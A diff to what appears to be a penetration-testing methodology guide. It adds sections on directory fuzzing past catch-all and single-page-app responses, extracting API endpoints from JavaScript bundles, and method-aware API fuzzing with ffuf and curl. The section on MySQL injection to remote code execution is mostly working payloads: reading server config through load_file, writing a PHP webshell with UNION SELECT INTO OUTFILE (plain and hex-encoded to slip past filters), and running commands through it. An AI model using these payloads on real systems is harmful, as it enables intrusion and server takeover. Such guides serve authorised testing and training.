@@ -227,6 +227,35 @@ xargs -a /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -
 
 > **Tip:** Other request-attribute gates that masquerade as broken fuzzing — check `Referer`, `X-Forwarded-For`, `X-Original-URL`, `Accept-Language`, and missing/wrong `Host`. Same fix: pin the header in the fuzzer to a browser-realistic value.
 
+#### 1.2.2 Catch-all / SPA Responses (every path returns 200) — filter, don't brute blindly
+
+If pinning a browser UA (1.2.1) does **not** change the all-200 symptom, the server has a **catch-all route**, not a UA gate — and un-filtered brute-forcing returns pure noise (every wordlist entry "hits"). Two common sources:
+- **SPA** (React / Vue / vanilla): the web root serves `index.html` for every unknown path so client-side routing works. Tell-tale — landing HTML is a stub with `<div id="app">` / `<div id="root">` + a `/assets/*.js` bundle and little else.
+- **Framework wildcard / reverse-proxy default**: every unmatched path falls through to one handler.
+
+Filter the catch-all, or you will miss real endpoints hiding underneath it:
+```bash
+# 1. Measure the catch-all body for a guaranteed-nonexistent path
+curl -sk "https://<TARGET>/nonexistent-$RANDOM" | wc -c          # e.g. 908 bytes
+
+# 2. Re-fuzz filtering that size (-fs) or word count (-fw) — real files differ from the catch-all
+ffuf -u https://<TARGET>/FUZZ -w <wordlist> -mc all -fs 908
+
+# 3. Better — let ffuf auto-calibrate the catch-all itself (no manual size)
+ffuf -u https://<TARGET>/FUZZ -w <wordlist> -mc all -ac         # feroxbuster: --auto-tune / --filter-similar-to
+```
+
+**On a SPA the real attack surface is the API the bundle calls, not the filesystem:**
+```bash
+curl -sk https://<TARGET>/assets/app.js -o app.js
+js-beautify app.js | grep -iE "fetch|/api/|/v1/|/v2/|axios|url:"   # find endpoints in the bundle
+# Obfuscated bundle (obfuscator.io string-arrays, e.g. "W4/cK8o3W...")? static extraction fails —
+# run the app in a browser and watch DevTools Network, or proxy through Burp, to capture live XHR/fetch.
+# Source maps expose original source — but VERIFY it's a real map, not the catch-all index:
+curl -sk https://<TARGET>/assets/app.js.map | head -c 24          # {"version":3 = real ; <!doctype = catch-all lie
+```
+Then attack the discovered API — and method-fuzz it, because GET may return 405 for every path (Phase 6.1).
+
 ### 1.3 Virtual Host / Subdomain Discovery
 ```bash
 # Vhost brute-force — HTTP
@@ -1358,6 +1387,36 @@ for p in paths:
 > **Tip:** If quoted path returns NULL but hex works, the app is filtering quotes — default to hex-encoded paths for the rest of the engagement.
 
 > **OPSEC:** Three NULL failure modes — (1) FILE privilege missing on the MySQL user, (2) `secure_file_priv` restricts reads to a specific directory, (3) target file unreadable to the `mysqld` OS user. Confirm pre-conditions before assuming the bypass failed.
+
+#### 3.1.6 MySQL File Write → Webshell via UNION SELECT … INTO OUTFILE (SQLi → RCE)
+
+The write counterpart of 3.1.5: with the **same** `FILE` privilege + permissive `secure_file_priv`, `INTO OUTFILE` drops attacker-controlled bytes to disk. Aim it at the webroot and you have RCE — this is the standard *manual* SQLi→shell path for PHP + MySQL single-query UNION injections, where stacked-query RCE (`xp_cmdshell` / `COPY … FROM PROGRAM`) is unavailable.
+
+```sql
+-- 1. Pre-conditions (same checks as 3.1.5): FILE priv + secure_file_priv permits writes
+'   UNION SELECT @@secure_file_priv,2-- -           -- '' or NULL = write anywhere; a dir path = only there
+'   UNION SELECT current_user(),2-- -               -- confirm user; verify it holds FILE (3.1.5 privilege query)
+
+-- 2. Find the webroot to target — read the server config via load_file (3.1.5)
+'   UNION SELECT load_file('/etc/nginx/sites-enabled/default'),2-- -    -- nginx: look for "root /var/www/html;"
+--  Apache: /etc/apache2/sites-enabled/000-default.conf  → "DocumentRoot"
+
+-- 3. Write a PHP webshell into the webroot
+'   UNION SELECT '<?php system($_GET[0]); ?>' INTO OUTFILE '/var/www/html/s.php'-- -
+```
+
+> **Filter / case-mangling bypass (critical):** if the app lowercases or strips quotes from your input, a plaintext `<?php … $_GET …?>` is corrupted on disk — `$_GET` becomes `$_get`, and PHP superglobals are **case-sensitive**, so the shell silently fails. Write the payload as a **hex literal** — MySQL decodes it to the exact bytes regardless of the app's mangling:
+> ```bash
+> echo -n '<?php system($_GET[0]); ?>' | xxd -ps | tr -d '\n'   # 3c3f7068702073797374656d28245f4745545b305d293b203f3e
+> ```
+> ```sql
+> '   UNION SELECT 0x3c3f7068702073797374656d28245f4745545b305d293b203f3e INTO OUTFILE '/var/www/html/s.php'-- -
+> ```
+> Then `curl 'http://<TARGET>/s.php?0=id'` → RCE; upgrade to a reverse shell via [shells-and-payloads.md](shells-and-payloads.md).
+
+> **Gotchas:** `INTO OUTFILE` writes the entire result set — make the base query return 0 rows (inject a non-matching value before the UNION) so only the webshell row lands in the file. It also **will not overwrite** an existing file — pick a fresh name each attempt.
+
+> **OPSEC:** 🔴 a webshell on disk is a file-integrity/EDR alert (same signature class as sqlmap `--os-shell`). Engagement/exam only; for disclosure, prove the write primitive with a benign marker file rather than dropping a live shell.
 
 ### 3.2 Command Injection
 
@@ -5339,8 +5398,17 @@ httpx -u https://<TARGET>/<URL> -client-cert client.cer -client-key client.key
 /api, /api/v1, /api/v2, /graphql, /swagger, /swagger-ui
 /api-docs, /openapi.json, /swagger.json, /v1/docs
 
-# Fuzz API endpoints
+# Fuzz API endpoints (GET)
 ffuf -u http://<TARGET>/api/FUZZ -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt
+
+# METHOD-AWARE DISCOVERY — many APIs method-gate: GET returns 405 for EVERY path
+# (real and fake alike), so GET-fuzzing finds nothing. Confirm the gate, then fuzz with the
+# accepted verb and filter 404 — bogus endpoint -> 404, real endpoint -> 200/400/401/422.
+curl -sk -o /dev/null -w 'GET  %{http_code}\n'         https://<TARGET>/api/v1/bogus$RANDOM   # 405 = method-gated
+curl -sk -o /dev/null -w 'POST %{http_code}\n' -X POST https://<TARGET>/api/v1/bogus$RANDOM   # 404 = POST distinguishes
+ffuf -u https://<TARGET>/api/v1/FUZZ -X POST -H 'Content-Type: application/json' -d '{}' \
+  -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt -mc all -fc 404
+# Repeat per version prefix (/api/v1, /api/v2 ...) — versions often differ in exposed routes and auth (6.2).
 
 # GraphQL introspection
 curl -X POST http://<TARGET>/graphql -H "Content-Type: application/json" -d '{"query":"{__schema{types{name,fields{name}}}}"}'
